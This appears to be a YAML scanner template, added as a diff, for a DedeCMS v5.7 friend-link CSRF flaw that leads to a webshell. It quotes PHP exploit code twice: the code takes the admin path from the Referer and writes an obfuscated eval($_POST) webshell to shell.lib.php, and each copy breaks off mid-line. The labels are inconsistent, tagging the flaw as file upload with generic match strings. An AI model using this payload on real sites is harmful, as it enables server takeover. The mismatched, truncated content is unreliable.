@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-20065'
+Name: 'DedeCMS_v5.7_友情链接CSRF_GetShell'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/DedeCMS/DedeCMS-V5.7-GBK-SP2-20170315/uploads/dede/tpl.php?action=savetagfile&actiondo=addnewtag&content=%3C?@eval'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】DedeCMS_v5.7_友情链接CSRF_GetShell
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EDedeCMS_v5.7_友情链接CSRF_GetShell%3C/h1%3E
+  %3Ch2%3EAffected Version%3C/h2%3E
+  %3Cp%3EDedeCMS-V5.7-UTF8-SP2 （ 发布日期 2017-03-15 ）%3C/p%3E
+  %3Cp%3E下载地址： 链接: %3Ca href="https://pan.baidu.com/s/1bprjPx1"%3Ehttps://pan.baidu.com/s/1bprjPx1%3C/a%3E 密码: mwdq%3C/p%3E
+  %3Ch2%3EPoC%3C/h2%3E
+  %3Cp%3E该版本在新建&修改标签功能（可以写PHP文件到本地）存在CSRF漏洞，通过申请友情链接的方式，诱使管理员点击，从而从 Referer 中拿到 后台路径，进而以管理员的身份写一句话到服务器上 GetShell 。%3C/p%3E
+  %3Cp%3E测试：%3C/p%3E
+  %3Col%3E
+  %3Cli%3E申请友链%3C/li%3E
+  %3C/ol%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270352925131.png" alt="image"%3E%3C/p%3E
+  %3Col start="2"%3E
+  %3Cli%3E编辑 友链 信息%3C/li%3E
+  %3C/ol%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270352966551.png" alt="image"%3E%3C/p%3E
+  %3Cp%3Ededecms_csrf.php 的内容如下：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<?php
+  $referer = $_SERVER['HTTP_REFERER'];
+  $dede_login = str_replace("friendlink_main.php","",$referer);//去掉friendlink_main.php，取得dede后台的路径
+  $muma = '<'.'?'.'@'.'e'.'v'.'a'.'l'.'('.'$'.'_'.'P'.'O'.'S'.'T'.'['.'\''.'c'.'\''.']'.')'.';'.'?'.'>';
+  $exp = 'tpl.php?action=savetagfile&actiondo=addnewtag&content='. $muma .'&filename=shell.lib.php';
+  $url = $dede_lo
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-64494）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164494
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270352925131.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270352966551.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270352141912.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: DedeCMS_v5.7_友情链接CSRF_GetShell
+    Description: |
+      【语料描述】DedeCMS_v5.7_友情链接CSRF_GetShell
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EDedeCMS_v5.7_友情链接CSRF_GetShell%3C/h1%3E
+      %3Ch2%3EAffected Version%3C/h2%3E
+      %3Cp%3EDedeCMS-V5.7-UTF8-SP2 （ 发布日期 2017-03-15 ）%3C/p%3E
+      %3Cp%3E下载地址： 链接: %3Ca href="https://pan.baidu.com/s/1bprjPx1"%3Ehttps://pan.baidu.com/s/1bprjPx1%3C/a%3E 密码: mwdq%3C/p%3E
+      %3Ch2%3EPoC%3C/h2%3E
+      %3Cp%3E该版本在新建&修改标签功能（可以写PHP文件到本地）存在CSRF漏洞，通过申请友情链接的方式，诱使管理员点击，从而从 Referer 中拿到 后台路径，进而以管理员的身份写一句话到服务器上 GetShell 。%3C/p%3E
+      %3Cp%3E测试：%3C/p%3E
+      %3Col%3E
+      %3Cli%3E申请友链%3C/li%3E
+      %3C/ol%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270352925131.png" alt="image"%3E%3C/p%3E
+      %3Col start="2"%3E
+      %3Cli%3E编辑 友链 信息%3C/li%3E
+      %3C/ol%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270352966551.png" alt="image"%3E%3C/p%3E
+      %3Cp%3Ededecms_csrf.php 的内容如下：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<?php
+      $referer = $_SERVER['HTTP_REFERER'];
+      $dede_login = str_replace("friendlink_main.php","",$referer);//去掉friendlink_main.php，取得dede后台的路径
+      $muma = '<'.'?'.'@'.'e'.'v'.'a'.'l'.'('.'$'.'_'.'P'.'O'.'S'.'T'.'['.'\''.'c'.'\''.']'.')'.';'.'?'.'>';
+      $exp = 'tpl.php?action=savetagfile&actiondo=addnewtag&content='. $muma .'&filename=shell.lib.php';
+      $url = $dede_lo
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-64494）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-64494)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-64494). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
